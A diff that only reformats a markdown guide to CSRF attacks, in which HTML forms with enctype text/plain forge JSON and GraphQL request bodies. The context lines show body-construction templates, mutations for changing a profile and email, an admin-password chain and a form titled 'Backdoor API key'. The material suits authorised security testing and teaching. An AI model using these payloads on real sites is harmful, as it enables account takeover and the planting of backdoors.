@@ -19,7 +19,7 @@
 HTML forms support three `enctype` values:
 
 | `enctype` | Body format | CORS preflight? |
-| ---|---|---|
+| --- | --- | --- |
 | `application/x-www-form-urlencoded` | `key=value&key2=value2` | No |
 | `multipart/form-data` | MIME parts | No |
 | `text/plain` | Raw `name=value` | No |
@@ -27,6 +27,7 @@ HTML forms support three `enctype` values:
 Browser constructs body as `<name>=<value>` — literal `=` between field's `name` and `value`. Place JSON prefix in `name`, suffix in `value`; `=` lands in dummy field server ignores.
 
 **Body construction:**
+
 ```yaml
 name:  {"key":"real_value","ignore_me":"
 value: test"}
@@ -106,14 +107,17 @@ make_csrf_form(
 ## Variant 2: GraphQL Mutations via `text/plain` Form
 
 **Format A — Trailing `=` absorbed (array-wrapped):**
+
 ```
 name:  [{"operationName":"Mutation","variables":{...},"query":"..."}]
 value: (empty)
 Sent:  [{"operationName":"Mutation","variables":{...},"query":"..."}]=
 ```
+
 Most GraphQL servers ignore trailing `=` on array-wrapped requests.
 
 **Format B — Dummy key absorbs `=`:**
+
 ```
 name:  {"query":"mutation { ... }","ignore_me":"
 value: test"}
@@ -147,6 +151,7 @@ Sent:  {"query":"mutation { ... }","ignore_me":"=test"}
 ```
 
 **High-value mutations:**
+
 ```graphql
 mutation UpdateProfile($input: ProfileInput) { updateProfile(input: $input) { id } }
 mutation ChangeEmail($email: String!) { changeEmail(email: $email) { success } }
@@ -175,6 +180,7 @@ Browser auto-attaches `Authorization` header to HTML form POST when Basic Auth c
 Sent: `{"params":["--set-admin-password","-passwd","=NewPass123!@#"]}` — `=` prefix accepted in password string.
 
 **Additional chains:**
+
 ```html
 <!-- Backdoor API key -->
 <form action="https://admin.target.example.com:8443/api/v2/auth/keys" method="POST" enctype="text/plain">
